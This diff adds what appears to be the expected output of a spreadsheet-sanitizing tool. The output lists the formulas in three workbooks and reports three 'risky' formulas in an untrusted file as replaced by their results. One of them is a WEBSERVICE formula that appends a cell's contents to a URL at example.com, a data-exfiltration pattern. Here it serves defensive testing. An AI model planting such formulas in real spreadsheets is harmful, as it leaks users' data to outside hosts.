@@ -1,0 +1,15 @@
+risky formulas in template.xlsx: 0
+quote.xlsx
+D2  =B2*C2  result 450
+E2  =D2:D4*1.1 (array E2:E4)  result 495
+D3  =B3*C3  result 140
+D4  =B4*C4  result 180
+B5  =SUM(B2:B4)  result 19
+D5  =SUM(D2:D4)  result 770
+E5  =SUM(E2:E4)  result 847
+risky formulas in untrusted.xlsx: 3
+  replaced by its result: B2 WEBSERVICE("https://example.com/?"&A2)
+  replaced by its result: B3 HYPERLINK("https://example.com/"&A3,"Open")
+  replaced by its result: B4 [1]Prices!B4
+untrusted-copy.xlsx
+B5  =COUNTA(A2:A4)  result 3
